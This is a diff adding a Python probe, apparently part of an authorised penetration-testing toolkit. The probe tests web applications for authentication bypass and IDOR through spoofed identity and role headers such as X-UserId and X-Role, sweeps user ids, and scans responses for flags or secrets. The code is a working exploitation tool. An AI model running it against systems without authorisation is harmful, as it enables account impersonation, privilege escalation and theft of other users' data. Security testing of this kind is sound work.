@@ -1,0 +1,293 @@
+#!/usr/bin/env python3
+"""Trusted identity / role request-header probe (auth bypass & header IDOR).
+
+Some apps derive the *authenticated identity* or *role* from a client-controlled
+request header — ``X-UserId``, ``X-User``, ``X-Account-Id``, ``X-Remote-User``,
+``X-Role``, ``X-Is-Admin`` … — instead of from the session/token. An attacker then
+sets or changes that header to impersonate another user or elevate privilege,
+with no valid session at all (CWE-290 Authentication Bypass by Spoofing / CWE-639
+Authorization Bypass Through User-Controlled Key).
+
+Discovery-driven and app-agnostic. For each candidate endpoint (discovered URLs +
+a small set of conventional authenticated paths under each base), it compares a
+baseline request to requests carrying each candidate identity/role header, and
+confirms on one of three robust signals:
+
+  (A) Auth bypass — baseline is a redirect/401/403/login page, but the header turns
+      it into a substantive 200 (access granted without a session).
+  (B) Header IDOR — baseline is 200, and two *different* header values yield two
+      *different* 200 bodies (the header selects whose data is returned).
+  (C) Trusted-identity oracle — an identity error echoes the injected value in an
+      auth context ("invalid UserID (1)"), and the echo *tracks* the value across
+      two probes (the header is parsed as identity, not a static error).
+
+On confirmation it sweeps a small value set and scans every captured body for a
+flag/secret pattern, attaching any hit as proof of impact. GET-only, bounded,
+in-scope only, read-only (never mutates), never raises. Emits {findings,trace}.
+"""
+from __future__ import annotations
+
+import argparse
+import hashlib
+import json
+import re
+import sys
+import time
+from urllib.parse import urlparse
+
+try:
+    import requests
+except Exception as e:  # pragma: no cover
+    print(json.dumps({"error": f"requests not available: {e}", "findings": []}))
+    sys.exit(0)
+
+_UA = "vapt-header-auth-probe/1.0 (authorized assessment)"
+_TIMEOUT = 12
+# Headers apps commonly (mis)trust as the authenticated identity.
+_ID_HEADERS = (
+    "X-UserId", "X-User-Id", "X-User", "X-Username", "X-Uid", "X-User-Name",
+    "X-Account-Id", "X-AccountId", "X-Customer-Id", "X-Client-Id", "X-Profile-Id",
+    "X-Remote-User", "X-Forwarded-User", "X-Auth-User", "X-Authenticated-User",
+    "X-Login", "X-Email", "X-Subject", "X-Principal",
+)
+# Headers apps commonly (mis)trust as the role/privilege.
+_ROLE_HEADERS = ("X-Role", "X-Roles", "X-User-Role", "X-Is-Admin", "X-Admin",
+                 "X-Privilege", "X-Access-Level", "X-Groups", "X-Scope")
+_ID_VALUES = ("1", "2", "3", "0", "1000", "10000")
+_ROLE_VALUES = ("admin", "administrator", "superadmin", "root", "true", "1")
+# Conventional authenticated endpoints to try under each base (conventions, not
+# app-specific routes) in case recon did not surface them.
+_CONV_PATHS = ("/dashboard", "/account", "/profile", "/me", "/home", "/admin",
+               "/settings", "/user", "/users", "/portal", "/app", "/api/me")
+_IDENT_KW = re.compile(r"(user\s?id|userid|account|identity|principal|subject|"
+                       r"\buid\b|login|username|customer)", re.IGNORECASE)
+_LOGIN_MARK = re.compile(r"(<input[^>]+type=[\"']?password|name=[\"']?password|"
+                         r"sign[\s-]?in|log[\s-]?in|please\s+log)", re.IGNORECASE)
+_SECRET_RE = re.compile(r"(?:flag|ctf|key|secret)\{[^}\s]{3,}\}|FLAG\{[^}\s]{3,}\}",
+                        re.IGNORECASE)
+_INSECURE = False
+
+
+def _sess():
+    s = requests.Session()
+    s.headers.update({"User-Agent": _UA, "Accept": "*/*"})
+    if _INSECURE:
+        s.verify = False
+    return s
+
+
+def _get(sess, url, headers, budget):
+    if budget[0] <= 0:
+        return None
+    budget[0] -= 1
+    for _ in range(2):
+        try:
+            r = sess.get(url, headers=headers or None, timeout=_TIMEOUT,
+                         allow_redirects=False)
+            time.sleep(0.05)
+            return r
+        except Exception:
+            time.sleep(0.3)
+    return None
+
+
+def _norm(text: str) -> str:
+    """Normalize a body for comparison: drop CSRF tokens / long hex / digits that
+    legitimately vary so we compare the structural content, not noise."""
+    t = re.sub(r"[0-9a-f]{16,}", "", text or "", flags=re.IGNORECASE)
+    t = re.sub(r"\d+", "", t)
+    t = re.sub(r"\s+", " ", t)
+    return t.strip()
+
+
+def _sig(text: str) -> str:
+    return hashlib.sha1(_norm(text).encode("utf-8", "replace")).hexdigest()
+
+
+def _is_login(resp) -> bool:
+    return bool(resp is not None and resp.status_code == 200
+                and _LOGIN_MARK.search(resp.text or ""))
+
+
+def _substantive(resp) -> bool:
+    return bool(resp is not None and resp.status_code == 200
+                and len((resp.text or "").strip()) > 80 and not _is_login(resp))
+
+
+def _scan_secret(*texts) -> str:
+    for t in texts:
+        m = _SECRET_RE.search(t or "")
+        if m:
+            return m.group(0)
+    return ""
+
+
+def _emit(findings, seen, url, header, value, kind, sev, evidence, secret=""):
+    key = (url, header, kind)
+    if key in seen:
+        return
+    seen.add(key)
+    f = {
+        "type": "trusted_auth_header", "severity": sev, "url": url,
+        "param": header, "confirmed": True, "method": "GET",
+        "request_body": f"GET {urlparse(url).path or '/'} with header {header}: {value}",
+        "response": evidence[:300],
+        "evidence": evidence,
+    }
+    if secret:
+        f["evidence"] = f"{evidence} — captured secret in response: {secret}"
+        f["secret"] = secret
+    findings.append(f)
+
+
+def _candidate_urls(target, raw_urls):
+    host = target.lower()
+    urls, bases = [], set()
+    for u in raw_urls.split(","):
+        u = u.strip().split("#")[0]
+        if not u.lower().startswith(("http://", "https://")):
+            continue
+        p = urlparse(u)
+        if (p.hostname or "").lower() != host:
+            continue
+        base = f"{p.scheme}://{p.netloc}"
+        bases.add(base)
+        clean = u.split("?")[0]
+        if clean not in urls:
+            urls.append(clean)
+    # add conventional authenticated endpoints under each discovered base
+    for base in list(bases)[:3]:
+        for cp in _CONV_PATHS:
+            cu = base + cp
+            if cu not in urls:
+                urls.append(cu)
+    return urls[:40]
+
+
+def _probe_url(sess, url, budget, findings, seen):
+    baseline = _get(sess, url, {}, budget)
+    if baseline is None:
+        return
+    base_status = baseline.status_code
+    base_sig = _sig(baseline.text) if base_status == 200 else ""
+    base_is_gate = base_status in (301, 302, 303, 307, 308, 401, 403) or _is_login(baseline)
+
+    for header in _ID_HEADERS:
+        if budget[0] <= 0:
+            return
+        bodies = {}   # value -> (status, sig, resp)
+        for val in _ID_VALUES[:4]:
+            r = _get(sess, url, {header: val}, budget)
+            if r is None:
+                continue
+            bodies[val] = (r.status_code, _sig(r.text), r)
+            # (A) auth bypass: gate -> substantive 200
+            if base_is_gate and _substantive(r):
+                sec = _scan_secret(r.text)
+                _emit(findings, seen, url, header, val, "auth_bypass", "critical",
+                      f"baseline was {base_status}{'/login' if _is_login(baseline) else ''}; "
+                      f"request with {header}: {val} returned 200 with content — "
+                      f"authentication bypassed via a trusted request header", sec)
+                return
+            # (C) identity oracle: auth error echoing the injected value
+            if r.status_code in (400, 401, 403) and val in (r.text or "") and _IDENT_KW.search(r.text or ""):
+                # confirm the echo tracks a second value
+                r2v = "778899"
+                r2 = _get(sess, url, {header: r2v}, budget)
+                if r2 is not None and r2v in (r2.text or "") and _IDENT_KW.search(r2.text or ""):
+                    _emit(findings, seen, url, header, val, "trusted_identity", "high",
+                          f"{header} is consumed as the identity: {header}: {val} -> "
+                          f"HTTP {r.status_code} echoing an identity error for the "
+                          f"supplied value (tracked across values) — the app trusts a "
+                          f"client-controlled identity header")
+                    # sweep for a valid id that returns the flag/secret
+                    _sweep_for_secret(sess, url, header, budget, findings, seen, val)
+                    return
+        # (B) header IDOR: two distinct substantive 200s differing from baseline
+        ok = [(v, s, sg, rp) for v, (s, sg, rp) in bodies.items()
+              if s == 200 and _substantive(rp)]
+        sigs = {sg for (_v, _s, sg, _rp) in ok}
+        if len(ok) >= 2 and len(sigs) >= 2 and (not base_sig or base_sig not in sigs):
+            v0 = ok[0][0]
+            sec = _scan_secret(*[rp.text for (_v, _s, _sg, rp) in ok])
+            _emit(findings, seen, url, header, v0, "idor", "high",
+                  f"{header} selects the returned record: distinct values yield "
+                  f"distinct 200 responses ({len(sigs)} distinct bodies) — horizontal "
+                  f"authorization bypass through a user-controlled header", sec)
+            return
+
+    for header in _ROLE_HEADERS:
+        if budget[0] <= 0:
+            return
+        for val in _ROLE_VALUES[:3]:
+            r = _get(sess, url, {header: val}, budget)
+            if r is None:
+                continue
+            if base_is_gate and _substantive(r):
+                sec = _scan_secret(r.text)
+                _emit(findings, seen, url, header, val, "role_bypass", "critical",
+                      f"baseline was {base_status}; request with role header "
+                      f"{header}: {val} returned 200 with content — privilege "
+                      f"escalation via a trusted role header", sec)
+                return
+            if base_status == 200 and _substantive(r) and _sig(r.text) != base_sig:
+                if len((r.text or "")) > len((baseline.text or "")) * 1.15:
+                    _emit(findings, seen, url, header, val, "role_bypass", "high",
+                          f"role header {header}: {val} changed the response "
+                          f"(larger/privileged content vs baseline) — the app trusts "
+                          f"a client-controlled role header")
+                    return
+
+
+def _sweep_for_secret(sess, url, header, budget, findings, seen, known_val):
+    """After confirming a trusted identity header, try a small set of plausible ids
+    to see if any returns the flag/secret. Bounded; stops on first hit. Generic —
+    small-int sweep only (large sparse ids are out of a safe automated budget)."""
+    for val in list(range(1, 13)) + [1000, 1001, 10000]:
+        if budget[0] <= 0:
+            return
+        r = _get(sess, url, {header: str(val)}, budget)
+        if r is None or r.status_code != 200:
+            continue
+        sec = _scan_secret(r.text)
+        if sec:
+            _emit(findings, seen, url, header, str(val), "auth_bypass", "critical",
+                  f"{header}: {val} returned another principal's data over HTTP 200 "
+                  f"via the trusted identity header", sec)
+            return
+
+
+def main() -> int:
+    global _INSECURE
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--target", required=True)
+    ap.add_argument("--urls", default="")
+    ap.add_argument("--insecure", action="store_true")
+    args = ap.parse_args()
+    _INSECURE = bool(args.insecure)
+    host = (urlparse(args.target if "://" in args.target else "//" + args.target).hostname
+            or args.target).lower()
+
+    urls = _candidate_urls(host, args.urls)
+    if not urls:
+        print(json.dumps({"findings": [], "trace": [{"note": "no in-scope urls"}]}))
+        return 0
+
+    sess = _sess()
+    budget = [220]
+    findings, seen = [], set()
+    for url in urls:
+        if budget[0] <= 0:
+            break
+        try:
+            _probe_url(sess, url, budget, findings, seen)
+        except Exception:
+            continue
+
+    print(json.dumps({"findings": findings, "trace": [{"urls_tested": len(urls)}],
+                      "budget_used": 220 - budget[0]}))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
